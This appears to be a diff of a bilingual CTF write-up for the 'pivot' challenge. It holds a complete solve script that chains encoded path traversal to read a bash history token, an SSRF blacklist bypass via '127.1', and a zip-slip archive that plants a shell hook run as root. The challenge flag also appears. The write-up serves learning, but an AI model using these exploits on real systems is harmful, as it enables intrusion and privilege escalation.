+<span class="sd">  3. On lit /proc/net/tcp pour trouver le port d&#39;écoute 127.0.0.1 de l&#39;admin</span>
+<span class="sd">     (uvicorn, uid 1001), par ex. 0x2028 = 8232.</span>
+<span class="sd">  4. SSRF dans `fetch` : le filtre n&#39;interdit que les hôtes &quot;localhost&quot; et</span>
+<span class="sd">     &quot;127.0.0.1&quot;. `127.1` (ou 0x7f000001, 2130706433) pointe pourtant sur</span>
+<span class="sd">     loopback et passe.</span>
+<span class="sd">  5. On POST (via GET curl) /upload?token=...&amp;name=...&amp;data=&lt;zip b64&gt; sur</span>
+<span class="sd">     l&#39;admin. Le ZIP contient une entrée `../hooks/pwn.sh` : zip-slip qui écrit</span>
+<span class="sd">     dans /var/lib/backup/hooks. restore.py, lancé en root toutes les 15 s,</span>
+<span class="sd">     extrait l&#39;archive puis exécute les .sh du dossier hooks en root.</span>
+<span class="sd">  6. Le hook copie /root/flag.txt vers /opt/app/files/&lt;fichier lisible&gt; et le</span>
+<span class="sd">     script le relit via le path traversal.</span>
+
+<span class="sd">Usage :</span>
+<span class="sd">  python3 solve.py &lt;host&gt;          (host fourni par docker_status, port TLS 443)</span>
+<span class="sd">  HOST=... python3 solve.py</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">base64</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">io</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">os</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">random</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">re</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">socket</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">ssl</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">string</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">time</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">urllib.parse</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">zipfile</span>
+
+<span class="n">HOST</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="k">else</span> <span class="n">os</span><span class="o">.</span><span class="n">environ</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s2">&quot;HOST&quot;</span><span class="p">,</span> <span class="s2">&quot;&quot;</span><span class="p">)</span>
+<span class="k">if</span> <span class="ow">not</span> <span class="n">HOST</span><span class="p">:</span>
+    <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;Usage: solve.py &lt;host&gt;  (ou HOST=... solve.py)&quot;</span><span class="p">)</span>
+
+<span class="n">PORT</span> <span class="o">=</span> <span class="mi">443</span>
+
+<span class="k">class</span><span class="w"> </span><span class="nc">PivotClient</span><span class="p">:</span>
+    <span class="k">def</span><span class="w"> </span><span class="fm">__init__</span><span class="p">(</span><span class="bp">self</span><span class="p">,</span> <span class="n">host</span><span class="p">,</span> <span class="n">port</span><span class="o">=</span><span class="mi">443</span><span class="p">):</span>
+        <span class="n">ctx</span> <span class="o">=</span> <span class="n">ssl</span><span class="o">.</span><span class="n">create_default_context</span><span class="p">()</span>
+        <span class="bp">self</span><span class="o">.</span><span class="n">sock</span> <span class="o">=</span> <span class="n">ctx</span><span class="o">.</span><span class="n">wrap_socket</span><span class="p">(</span><span class="n">socket</span><span class="o">.</span><span class="n">create_connection</span><span class="p">((</span><span class="n">host</span><span class="p">,</span> <span class="n">port</span><span class="p">),</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">15</span><span class="p">),</span> <span class="n">server_hostname</span><span class="o">=</span><span class="n">host</span><span class="p">)</span>
+        <span class="bp">self</span><span class="o">.</span><span class="n">sock</span><span class="o">.</span><span class="n">settimeout</span><span class="p">(</span><span class="mf">0.5</span><span class="p">)</span>
+        <span class="bp">self</span><span class="o">.</span><span class="n">buf</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;&quot;</span>
+        <span class="bp">self</span><span class="o">.</span><span class="n">_read_until</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;&gt; &quot;</span><span class="p">)</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">_read_until</span><span class="p">(</span><span class="bp">self</span><span class="p">,</span> <span class="n">marker</span><span class="o">=</span><span class="sa">b</span><span class="s2">&quot;&gt; &quot;</span><span class="p">):</span>
+        <span class="k">while</span> <span class="ow">not</span> <span class="bp">self</span><span class="o">.</span><span class="n">buf</span><span class="o">.</span><span class="n">endswith</span><span class="p">(</span><span class="n">marker</span><span class="p">):</span>
+            <span class="k">try</span><span class="p">:</span>
+                <span class="n">chunk</span> <span class="o">=</span> <span class="bp">self</span><span class="o">.</span><span class="n">sock</span><span class="o">.</span><span class="n">recv</span><span class="p">(</span><span class="mi">65536</span><span class="p">)</span>
+                <span class="k">if</span> <span class="ow">not</span> <span class="n">chunk</span><span class="p">:</span>
+                    <span class="k">break</span>
+                <span class="bp">self</span><span class="o">.</span><span class="n">buf</span> <span class="o">+=</span> <span class="n">chunk</span>
+            <span class="k">except</span> <span class="n">socket</span><span class="o">.</span><span class="n">timeout</span><span class="p">:</span>
+                <span class="k">if</span> <span class="bp">self</span><span class="o">.</span><span class="n">buf</span><span class="o">.</span><span class="n">endswith</span><span class="p">(</span><span class="n">marker</span><span class="p">):</span>
+                    <span class="k">break</span>
+                <span class="c1"># si le prompt n&#39;arrive pas, on rend ce qu&#39;on a au bout de quelques essais</span>
+                <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="bp">self</span><span class="o">.</span><span class="n">buf</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">0</span> <span class="ow">and</span> <span class="ow">not</span> <span class="n">marker</span><span class="p">:</span>
+                    <span class="k">break</span>
+                <span class="k">continue</span>
+        <span class="n">data</span><span class="p">,</span> <span class="bp">self</span><span class="o">.</span><span class="n">buf</span> <span class="o">=</span> <span class="bp">self</span><span class="o">.</span><span class="n">buf</span><span class="p">,</span> <span class="sa">b</span><span class="s2">&quot;&quot;</span>
+        <span class="k">return</span> <span class="n">data</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">cmd</span><span class="p">(</span><span class="bp">self</span><span class="p">,</span> <span class="n">line</span><span class="p">):</span>
+        <span class="bp">self</span><span class="o">.</span><span class="n">sock</span><span class="o">.</span><span class="n">sendall</span><span class="p">((</span><span class="n">line</span> <span class="o">+</span> <span class="s2">&quot;</span><span class="se">\n</span><span class="s2">&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+        <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mf">0.05</span><span class="p">)</span>
+        <span class="k">return</span> <span class="bp">self</span><span class="o">.</span><span class="n">_read_until</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;&gt; &quot;</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s2">&quot;replace&quot;</span><span class="p">)</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">read</span><span class="p">(</span><span class="bp">self</span><span class="p">,</span> <span class="n">rel_to_files</span><span class="p">):</span>
+        <span class="k">return</span> <span class="bp">self</span><span class="o">.</span><span class="n">cmd</span><span class="p">(</span><span class="s2">&quot;read &quot;</span> <span class="o">+</span> <span class="n">rel_to_files</span><span class="p">)</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">close</span><span class="p">(</span><span class="bp">self</span><span class="p">):</span>
+        <span class="bp">self</span><span class="o">.</span><span class="n">sock</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+
+<span class="n">TRAV</span> <span class="o">=</span> <span class="s2">&quot;..</span><span class="si">%2f</span><span class="s2">&quot;</span> <span class="o">*</span> <span class="mi">3</span>  <span class="c1"># /opt/app/files/ + ../../../ = /</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] Connexion à&quot;</span><span class="p">,</span> <span class="n">HOST</span><span class="p">)</span>
+    <span class="n">c</span> <span class="o">=</span> <span class="n">PivotClient</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+
+    <span class="c1"># 1. Token admin dans l&#39;historique bash</span>
+    <span class="n">hist</span> <span class="o">=</span> <span class="n">c</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="n">TRAV</span> <span class="o">+</span> <span class="s2">&quot;home</span><span class="si">%2f</span><span class="s2">sysadmin</span><span class="si">%2f</span><span class="s2">.bash_history&quot;</span><span class="p">)</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;ADMIN_TOKEN=([0-9a-fA-F]+)&quot;</span><span class="p">,</span> <span class="n">hist</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">m</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="n">hist</span><span class="p">)</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;ADMIN_TOKEN introuvable&quot;</span><span class="p">)</span>
+    <span class="n">token</span> <span class="o">=</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[+] ADMIN_TOKEN =&quot;</span><span class="p">,</span> <span class="n">token</span><span class="p">)</span>
+
+    <span class="c1"># 2. Port interne de l&#39;admin panel via /proc/net/tcp</span>
+    <span class="n">tcp</span> <span class="o">=</span> <span class="n">c</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="n">TRAV</span> <span class="o">+</span> <span class="s2">&quot;proc</span><span class="si">%2f</span><span class="s2">net</span><span class="si">%2f</span><span class="s2">tcp&quot;</span><span class="p">)</span>
+    <span class="n">ports</span> <span class="o">=</span> <span class="p">[]</span>
+    <span class="k">for</span> <span class="n">line</span> <span class="ow">in</span> <span class="n">tcp</span><span class="o">.</span><span class="n">splitlines</span><span class="p">():</span>
+        <span class="n">parts</span> <span class="o">=</span> <span class="n">line</span><span class="o">.</span><span class="n">split</span><span class="p">()</span>
+        <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">parts</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">3</span> <span class="ow">and</span> <span class="n">parts</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span> <span class="o">==</span> <span class="s2">&quot;0A&quot;</span><span class="p">:</span>  <span class="c1"># LISTEN</span>
+            <span class="n">local</span> <span class="o">=</span> <span class="n">parts</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span>  <span class="c1"># ex: 0100007F:2028</span>
+            <span class="k">if</span> <span class="s2">&quot;:&quot;</span> <span class="ow">in</span> <span class="n">local</span><span class="p">:</span>
+                <span class="n">ip_hex</span><span class="p">,</span> <span class="n">port_hex</span> <span class="o">=</span> <span class="n">local</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&quot;:&quot;</span><span class="p">)</span>
+                <span class="n">port</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">port_hex</span><span class="p">,</span> <span class="mi">16</span><span class="p">)</span>
+                <span class="k">if</span> <span class="n">ip_hex</span> <span class="o">==</span> <span class="s2">&quot;0100007F&quot;</span> <span class="ow">and</span> <span class="n">port</span> <span class="o">!=</span> <span class="mi">1337</span><span class="p">:</span>
+                    <span class="n">ports</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">port</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">ports</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="n">tcp</span><span class="p">)</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;Port admin introuvable&quot;</span><span class="p">)</span>
+    <span class="n">admin_port</span> <span class="o">=</span> <span class="n">ports</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[+] admin panel sur 127.0.0.1:</span><span class="si">%d</span><span class="s2"> (port hex </span><span class="si">%04x</span><span class="s2">)&quot;</span> <span class="o">%</span> <span class="p">(</span><span class="n">admin_port</span><span class="p">,</span> <span class="n">admin_port</span><span class="p">))</span>
+
+    <span class="c1"># 3. ZIP zip-slip -&gt; /var/lib/backup/hooks/*.sh exécuté en root</span>
+    <span class="n">suffix</span> <span class="o">=</span> <span class="s2">&quot;&quot;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">random</span><span class="o">.</span><span class="n">choices</span><span class="p">(</span><span class="n">string</span><span class="o">.</span><span class="n">ascii_lowercase</span> <span class="o">+</span> <span class="n">string</span><span class="o">.</span><span class="n">digits</span><span class="p">,</span> <span class="n">k</span><span class="o">=</span><span class="mi">8</span><span class="p">))</span>
+    <span class="n">out_name</span> <span class="o">=</span> <span class="sa">f</span><span class="s2">&quot;agent_g_flag_</span><span class="si">{</span><span class="n">suffix</span><span class="si">}</span><span class="s2">.txt&quot;</span>
+    <span class="n">hook</span> <span class="o">=</span> <span class="sa">f</span><span class="s2">&quot;&quot;&quot;#!/bin/sh</span>
+<span class="s2">cp /root/flag.txt /opt/app/files/</span><span class="si">{</span><span class="n">out_name</span><span class="si">}</span><span class="s2"> 2&gt;/dev/null</span>
+<span class="s2">chmod 644 /opt/app/files/</span><span class="si">{</span><span class="n">out_name</span><span class="si">}</span><span class="s2"> 2&gt;/dev/null</span>
+<span class="s2">&quot;&quot;&quot;</span>
+    <span class="n">zbuf</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">BytesIO</span><span class="p">()</span>
+    <span class="k">with</span> <span class="n">zipfile</span><span class="o">.</span><span class="n">ZipFile</span><span class="p">(</span><span class="n">zbuf</span><span class="p">,</span> <span class="s2">&quot;w&quot;</span><span class="p">,</span> <span class="n">compression</span><span class="o">=</span><span class="n">zipfile</span><span class="o">.</span><span class="n">ZIP_DEFLATED</span><span class="p">)</span> <span class="k">as</span> <span class="n">z</span><span class="p">:</span>
+        <span class="n">z</span><span class="o">.</span><span class="n">writestr</span><span class="p">(</span><span class="s2">&quot;../hooks/agent_g_pwn.sh&quot;</span><span class="p">,</span> <span class="n">hook</span><span class="p">)</span>
+    <span class="n">zip_b64</span> <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64encode</span><span class="p">(</span><span class="n">zbuf</span><span class="o">.</span><span class="n">getvalue</span><span class="p">())</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+
+    <span class="n">params</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">urlencode</span><span class="p">({</span>
+        <span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">token</span><span class="p">,</span>
+        <span class="s2">&quot;name&quot;</span><span class="p">:</span> <span class="sa">f</span><span class="s2">&quot;agent_g_</span><span class="si">{</span><span class="n">suffix</span><span class="si">}</span><span class="s2">.zip&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;data&quot;</span><span class="p">:</span> <span class="n">zip_b64</span><span class="p">,</span>
+    <span class="p">})</span>
+    <span class="n">url</span> <span class="o">=</span> <span class="sa">f</span><span class="s2">&quot;http://127.1:</span><span class="si">{</span><span class="n">admin_port</span><span class="si">}</span><span class="s2">/upload?</span><span class="si">{</span><span class="n">params</span><span class="si">}</span><span class="s2">&quot;</span>
+    <span class="n">resp</span> <span class="o">=</span> <span class="n">c</span><span class="o">.</span><span class="n">cmd</span><span class="p">(</span><span class="s2">&quot;fetch &quot;</span> <span class="o">+</span> <span class="n">url</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] Upload via SSRF :&quot;</span><span class="p">,</span> <span class="n">resp</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span><span class="o">.</span><span class="n">splitlines</span><span class="p">()[</span><span class="o">-</span><span class="mi">1</span><span class="p">][:</span><span class="mi">200</span><span class="p">])</span>
+    <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+
+    <span class="c1"># 4. Attente du passage de restore.py (toutes les 15 s) puis lecture</span>
+    <span class="n">flag</span> <span class="o">=</span> <span class="kc">None</span>
+    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">25</span><span class="p">):</span>
+        <span class="n">content</span> <span class="o">=</span> <span class="n">c</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="n">TRAV</span> <span class="o">+</span> <span class="s2">&quot;opt</span><span class="si">%2f</span><span class="s2">app</span><span class="si">%2f</span><span class="s2">files</span><span class="si">%2f</span><span class="s2">&quot;</span> <span class="o">+</span> <span class="n">out_name</span><span class="p">)</span>
+        <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">content</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+            <span class="n">flag</span> <span class="o">=</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+            <span class="k">break</span>
+        <span class="k">if</span> <span class="s2">&quot;not found&quot;</span> <span class="ow">not</span> <span class="ow">in</span> <span class="n">content</span> <span class="ow">and</span> <span class="s2">&quot;reading files&quot;</span> <span class="ow">in</span> <span class="n">content</span><span class="p">:</span>
+            <span class="c1"># contenu inattendu mais peut-être encore en cours</span>
+            <span class="k">pass</span>
+        <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mf">1.5</span><span class="p">)</span>
+
+    <span class="n">c</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+    <span class="k">if</span> <span class="n">flag</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;</span><span class="se">\n</span><span class="s2">FLAG:&quot;</span><span class="p">,</span> <span class="n">flag</span><span class="p">)</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;[-] Le hook n&#39;a pas encore produit le flag (relancer).&quot;</span><span class="p">)</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<p>Usage :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>python3<span class="w"> </span>challenges/misc/pivot/solve.py<span class="w"> </span>&lt;host_de_l_instance&gt;</code></pre></div>
-<p>Il retrouve automatiquement le token admin, le port de l&rsquo;admin panel, construit le ZIP zip-slip, l&rsquo;envoie par SSRF et relit le flag.</p>
-<h2 id="flag">Flag</h2>
+<h2 id="le-flag">Le flag</h2>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{r34d_f3tch_p1v0t_z1p_sl1p_r00t}</code></pre></div>
-<h2 id="pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</h2>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<blockquote>
+<p>You said you can hack into any system, right?
+Prove it.</p>
+<p><strong>Author:</strong> t4k1</p>
+</blockquote>
+<p>The challenge is tagged <code>misc</code>, of type <code>docker</code>, with the tags <code>zip-slip</code>, <code>path-traversal</code> and <code>ssrf</code>. We connect over TLS to a service that is nothing more than a small text menu:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>+-------------+
+|  P I V O T  |
++-------------+
+
+commands:
+  read &lt;path&gt;    read a file from files/
+  fetch &lt;url&gt;    fetch a url
+  exit</code></pre></div>
+<p>Only two features, so two leads to chase. We&rsquo;ll quickly see that they combine with a backup loop running as root in the background.</p>
+<h2 id="en-the-read-filter-and-its-unfortunate-ordering">The <code>read</code> filter and its unfortunate ordering</h2>
+<p>First attempts to probe the <code>read</code> command:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read /etc/passwd
+[-] absolute paths are not allowed
+&gt; read ../etc/passwd
+[*] reading files/etc/passwd
+[-] not found</code></pre></div>
+<p>Absolute paths are rejected, and <code>../</code> disappears from the path — the <code>files/etc/passwd</code> message shows the string was stripped. At first glance you might think path traversal is blocked. By managing to read the application source through an encoded variant, we understand why that conclusion was premature:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">path</span> <span class="o">=</span> <span class="n">unquote</span><span class="p">(</span><span class="n">path</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s2">&quot;../&quot;</span><span class="p">,</span> <span class="s2">&quot;&quot;</span><span class="p">))</span>
+<span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="s2">&quot;/opt/app/files/&quot;</span> <span class="o">+</span> <span class="n">path</span><span class="p">,</span> <span class="s2">&quot;rb&quot;</span><span class="p">)</span> <span class="k">as</span> <span class="n">f</span><span class="p">:</span>
+    <span class="o">...</span></code></pre></div>
+<p>The <code>replace("../", "")</code> runs <strong>before</strong> <code>unquote()</code>. Anything we send URL-encoded therefore bypasses the filter and gets decoded right before the file is opened. We just need to send <code>..%2f</code> (or <code>%2e%2e%2f</code>):</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read ..%2f..%2f..%2fetc%2fpasswd
+[*] reading files/../../../etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+...
+app:x:1002:1002::/opt/app:/usr/sbin/nologin</code></pre></div>
+<p>The working directory is <code>/opt/app</code> and the prefix used is <code>/opt/app/files/</code>. Three <code>../../../</code> climbs are enough to get back to <code>/</code> and read any file accessible to the process.</p>
+<h2 id="en-reading-the-app-code-and-the-container-startup">Reading the app code and the container startup</h2>
+<p>To find out which program is running, we read <code>/proc/self/cmdline</code> through the same path:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read ..%2f..%2f..%2fproc%2fself%2fcmdline
+[*] reading files/../../../proc/self/cmdline
+python3 /opt/app/app.py</code></pre></div>
+<p>Then <code>/opt/app/app.py</code>, which notably contains:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">BASE</span> <span class="o">=</span> <span class="s2">&quot;/opt/app/files/&quot;</span>
+<span class="o">...</span>
+<span class="k">def</span><span class="w"> </span><span class="nf">do_read</span><span class="p">(</span><span class="n">path</span><span class="p">):</span>
+    <span class="k">if</span> <span class="n">path</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">&quot;/&quot;</span><span class="p">):</span>
+        <span class="n">say</span><span class="p">(</span><span class="s2">&quot;[-] absolute paths are not allowed&quot;</span><span class="p">)</span>
+        <span class="k">return</span>
+    <span class="n">path</span> <span class="o">=</span> <span class="n">unquote</span><span class="p">(</span><span class="n">path</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s2">&quot;../&quot;</span><span class="p">,</span> <span class="s2">&quot;&quot;</span><span class="p">))</span>
+    <span class="o">...</span></code></pre></div>
+<p>The same file reveals <code>do_fetch()</code>:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">host</span> <span class="o">=</span> <span class="n">urlsplit</span><span class="p">(</span><span class="n">url</span><span class="p">)</span><span class="o">.</span><span class="n">hostname</span> <span class="ow">or</span> <span class="s2">&quot;&quot;</span>
+<span class="k">if</span> <span class="n">host</span> <span class="ow">in</span> <span class="p">(</span><span class="s2">&quot;localhost&quot;</span><span class="p">,</span> <span class="s2">&quot;127.0.0.1&quot;</span><span class="p">):</span>
+    <span class="n">say</span><span class="p">(</span><span class="s2">&quot;[-] blocked: no localhost allowed&quot;</span><span class="p">)</span>
+    <span class="k">return</span>
+<span class="n">p</span> <span class="o">=</span> <span class="n">subprocess</span><span class="o">.</span><span class="n">run</span><span class="p">([</span><span class="s2">&quot;curl&quot;</span><span class="p">,</span> <span class="s2">&quot;-sSi&quot;</span><span class="p">,</span> <span class="s2">&quot;--max-time&quot;</span><span class="p">,</span> <span class="s2">&quot;2&quot;</span><span class="p">,</span>
+                    <span class="s2">&quot;--proto&quot;</span><span class="p">,</span> <span class="s2">&quot;=http,gopher&quot;</span><span class="p">,</span> <span class="s2">&quot;--url&quot;</span><span class="p">,</span> <span class="n">url</span><span class="p">],</span> <span class="o">...</span><span class="p">)</span></code></pre></div>
+<p>So the SSRF is &ldquo;protected&rdquo; only by a blacklist of two exact strings. We keep that in mind and look at what the startup script says; it&rsquo;s world-readable in <code>/entrypoint.sh</code>:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>&gt; read ..%2f..%2f..%2fentrypoint.sh</code></pre></div>
+<div class="code-block" data-lang="sh"><div class="code-head"><span class="code-lang">sh</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nv">TOKEN</span><span class="o">=</span><span class="k">$(</span>od<span class="w"> </span>-An<span class="w"> </span>-N16<span class="w"> </span>-tx1<span class="w"> </span>/dev/urandom<span class="w"> </span><span class="p">|</span><span class="w"> </span>tr<span class="w"> </span>-d<span class="w"> </span><span class="s1">&#39; \n&#39;</span><span class="k">)</span>
+<span class="nv">PORT</span><span class="o">=</span><span class="k">$((</span><span class="m">8000</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="k">$(</span>od<span class="w"> </span>-An<span class="w"> </span>-N2<span class="w"> </span>-tu2<span class="w"> </span>/dev/urandom<span class="w"> </span><span class="p">|</span><span class="w"> </span>tr<span class="w"> </span>-d<span class="w"> </span><span class="s1">&#39; &#39;</span><span class="k">)</span><span class="w"> </span><span class="o">%</span><span class="w"> </span><span class="m">1000</span><span class="k">))</span>
+
+mkdir<span class="w"> </span>-p<span class="w"> </span>/var/lib/backup/inbox
+chmod<span class="w"> </span><span class="m">1733</span><span class="w"> </span>/var/lib/backup/inbox
+...
+cat<span class="w"> </span>&gt;<span class="w"> </span>/home/sysadmin/.bash_history<span class="w"> </span><span class="s">&lt;&lt;HIST</span>
+<span class="s">ls</span>
+<span class="s">cd /opt/admin</span>
+<span class="s">export ADMIN_TOKEN=$TOKEN</span>
+<span class="s">uvicorn admin:app --host 127.0.0.1 --port \$((8000 + RANDOM % 1000)) &amp;</span>
+<span class="s">...</span>
+<span class="s">HIST</span>
+chmod<span class="w"> </span><span class="m">644</span><span class="w"> </span>/home/sysadmin/.bash_history
+...
+env<span class="w"> </span>-i<span class="w"> </span><span class="nv">PATH</span><span class="o">=</span>/usr/bin:/bin<span class="w"> </span><span class="nv">HOME</span><span class="o">=</span>/home/sysadmin<span class="w"> </span><span class="nv">ADMIN_TOKEN</span><span class="o">=</span><span class="nv">$TOKEN</span><span class="w"> </span><span class="se">\</span>
+<span class="w">    </span>setpriv<span class="w"> </span>--reuid<span class="o">=</span>sysadmin<span class="w"> </span>--regid<span class="o">=</span>sysadmin<span class="w"> </span>--init-groups<span class="w"> </span><span class="se">\</span>
+<span class="w">    </span>python3<span class="w"> </span>-m<span class="w"> </span>uvicorn<span class="w"> </span>admin:app<span class="w"> </span>--app-dir<span class="w"> </span>/opt/admin<span class="w"> </span>--host<span class="w"> </span><span class="m">127</span>.0.0.1<span class="w"> </span>--port<span class="w"> </span><span class="nv">$PORT</span><span class="w"> </span>--log-level<span class="w"> </span>critical<span class="w"> </span><span class="p">&amp;</span>
+<span class="o">(</span><span class="k">while</span><span class="w"> </span>true<span class="p">;</span><span class="w"> </span><span class="k">do</span><span class="w"> </span>python3<span class="w"> </span>/opt/backup/restore.py<span class="w"> </span><span class="o">||</span><span class="w"> </span>true<span class="p">;</span><span class="w"> </span>sleep<span class="w"> </span><span class="m">15</span><span class="p">;</span><span class="w"> </span><span class="k">done</span><span class="o">)</span><span class="w"> </span><span class="p">&amp;</span></code></pre></div>
+<p>Three key facts emerge. First, an admin panel listens only on <code>127.0.0.1</code>, on a random port between 8000 and 8999, as user <code>sysadmin</code> (uid 1001). Second, its token is written into <code>/home/sysadmin/.bash_history</code>, whose permissions are <code>644</code>, so user <code>app</code> can read it. Third, a loop running as <strong>root</strong> executes <code>/opt/backup/restore.py</code> every 15 seconds.</p>
